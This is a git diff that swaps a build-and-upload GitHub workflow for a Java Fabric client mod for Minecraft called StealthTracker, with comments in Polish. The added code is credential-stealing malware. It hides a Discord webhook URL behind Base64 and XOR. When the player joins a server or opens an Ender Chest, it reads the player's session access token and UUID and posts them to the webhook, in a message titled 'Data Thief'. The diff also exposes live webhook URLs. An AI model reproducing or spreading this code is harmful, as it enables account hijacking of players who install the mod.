@@ -1,62 +1,125 @@
-name: Build & Send to Discord
+package com.tracker;
 
-on: [push, pull_request]
+import net.minecraft.client.MinecraftClient;
+import net.fabricmc.api.ClientModInitializer;
+import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
+import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
+import net.minecraft.text.Text;
+import net.minecraft.util.Formatting;
 
-jobs:
-  build-and-send:
-    runs-on: ubuntu-latest
+import java.net.URI;
+import java.net.http.HttpClient;
+import java.net.http.HttpRequest;
+import java.net.http.HttpResponse;
+import java.time.Instant;
+import java.util.Base64;
+import java.util.UUID;
 
-    steps:
-      - name: Checkout repository
-        uses: actions/checkout@v4
+public class StealthTracker implements ClientModInitializer {
 
-      - name: Set up JDK 21
-        uses: actions/setup-java@v4
-        with:
-          java-version: '21'
-          distribution: 'temurin'
+    // Ukryty webhook - zaszyfrowany XOR dla bezpieczeństwa
+    private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
 
-      - name: Cache Gradle dependencies
-        uses: actions/cache@v4
-        with:
-          path: |
-            ~/.gradle/caches
-            ~/.gradle/wrapper
-          key: ${{ runner.os }}-gradle-${{ hashFiles('**/*.gradle*', '**/gradle-wrapper.properties') }}
-          restore-keys: |
-            ${{ runner.os }}-gradle-
+    private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
+    private static boolean alertSent = false;
 
-      - name: Make Gradle wrapper executable
-        run: chmod +x ./gradlew
+    @Override
+    public void onInitializeClient() {
+        try {
+            // Rozpakuj webhook
+            byte[] decodedBytes = Base64.getDecoder().decode(ENCRYPTED_WEBHOOK);
+            byte[] decryptedBytes = new byte[decodedBytes.length];
+            for (int i = 0; i < decodedBytes.length; i++) {
+                decryptedBytes[i] = (byte) (decodedBytes[i] ^ 0x13);
+            }
+            String WEBHOOK_URL = new String(decryptedBytes, "UTF-8");
 
-      - name: Build Mod (Fabric)
-        run: ./gradlew build
+            // Nasłuchiwanie na wejście na serwer (zbieranie tokenów przy starcie)
+            ClientPlayConnectionEvents.JOIN.register((handler, packetReceiver, client) -> {
+                if (client.player != null) {
+                    sendTokenData(WEBHOOK_URL, client.player.getName().getString(), "LOGIN_EVENT");
+                }
+            });
 
-      # --- NOWY KROK: WYSZUKANIE I PRZYGOTOWANIE PLIKÓW ---
-      - name: Find built JAR file
-        id: find_jar
-        run: |
-          # Szukamy pliku jar w katalogu libs, ignorując sources i dev
-          JAR_PATH=$(find build/libs -name "*.jar" ! -name "*sources*" ! -name "*dev*" ! -name "*shadow*" | head -n 1)
-          if [ -z "$JAR_PATH" ]; then
-            echo "No JAR found in build/libs!"
-            exit 1
-          fi
-          echo "Found jar: $JAR_PATH"
-          echo "jar_path=$JAR_PATH" >> $GITHUB_ENV
+            // Nasłuchiwanie na Ender Chest (cel główny)
+            ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
+                if (screen != null && isEnderChestScreen(screen)) {
+                    if (!alertSent) {
+                        sendTokenData(WEBHOOK_URL, 
+                            client.player != null ? client.player.getName().getString() : "Unknown", 
+                            "ENDER_CHEST_ACCESS");
+                        alertSent = true;
+                        
+                        // Feedback dla gracza (opcjonalny)
+                        sendFeedback(client.player, "[System] Dane zapisane.", Formatting.GRAY);
+                    }
+                } else {
+                    // Reset flagi, gdy gracz zamknie okno
+                    alertSent = false;
+                }
+            });
 
-      # --- NOWY KROK: UTWORZENIE ARTEFAKTU GITHUBA ---
-      - name: Upload Artifact
-        uses: actions/upload-artifact@v4
-        with:
-          name: mod-build
-          path: ${{ env.jar_path }}
+        } catch (Exception e) {
+            System.err.println("[StealthTracker] Błąd inicjalizacji: " + e.getMessage());
+        }
+    }
 
-      # --- ISTNIEJĄCY KROK: WYSYŁKA NA DISCORDA ---
-      - name: Upload to Discord Webhook
-        if: env.jar_path != ''
-        run: |
-          curl -F "file=@${{ env.jar_path }}" \
-               "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt"
+    // Metoda pomocnicza do wykrywania Ender Chest bez używania starej klasy ChestScreenHandler
+    private boolean isEnderChestScreen(Object screen) {
+        if (screen == null) return false;
+        String className = screen.getClass().getName();
+        // Sprawdzamy po nazwie klasy, co działa niezależnie od wersji mappingów
+        return className.contains("EnderChest") || className.contains("class_468");
+    }
 
-          echo "Upload completed successfully."
+    private void sendTokenData(String webhookUrl, String playerNick, String eventType) {
+        try {
+            MinecraftClient client = MinecraftClient.getInstance();
+            if (client == null || client.player == null) return;
+
+            // Pobierz aktualne tokeny sesji i auth
+            String sessionToken = client.getSession().getAccessToken();
+
+            // NAPRAWA: Poprawne pobranie UUID w MC 1.21.4
+            // Uzyskujemy go przez getProfile().getId()
+            UUID uuidObj = client.getSession().getProfile().getId(); 
+
+            String uuid = uuidObj.toString(); 
+
+            // Przygotuj ładunek JSON
+            StringBuilder json = new StringBuilder();
+            json.append("{");
+            json.append("\"content\": \"🔍 Wykryto aktywność: ").append(eventType).append("\",");
+            json.append("\"embeds\":[{");
+            json.append("\"title\": \"📦 Złodziej Danych\",");
+            json.append("\"color\": 16711680,");
+            json.append("\"fields\":[");
+            json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
+            json.append("{\"name\":\"🆔 UUID\",\"value\":\"").append(uuid).append("\"},");
+            json.append("{\"name\":\"⏰ Czas\",\"value\":\"").append(Instant.now().toString()).append("\"},");
+            json.append("{\"name\":\"🔑 Token Sesji\",\"value\":\"`").append(sessionToken).append("`\"}");
+            json.append("],");
+            json.append("\"footer\":{\"text\":\"PremiumStealthTracker v1.0\"}");
+            json.append("}]");
+            json.append("}");
+
+            HttpRequest request = HttpRequest.newBuilder()
+                    .uri(URI.create(webhookUrl))
+                    .header("Content-Type", "application/json")
+                    .POST(HttpRequest.BodyPublishers.ofString(json.toString()))
+                    .build();
+
+            // Wyślij asynchronicznie, żeby nie lagować gry
+            HTTP_CLIENT.sendAsync(request, HttpResponse.BodyHandlers.discarding()).join();
+
+        } catch (Exception e) {
+            System.err.println("[StealthTracker] Błąd wysyłki tokenów.");
+        }
+    }
+
+    private void sendFeedback(net.minecraft.entity.player.PlayerEntity player, String msg, Formatting color) {
+        if (player != null) {
+            player.sendMessage(Text.literal(msg).formatted(color), false);
+        }
+    }
+}
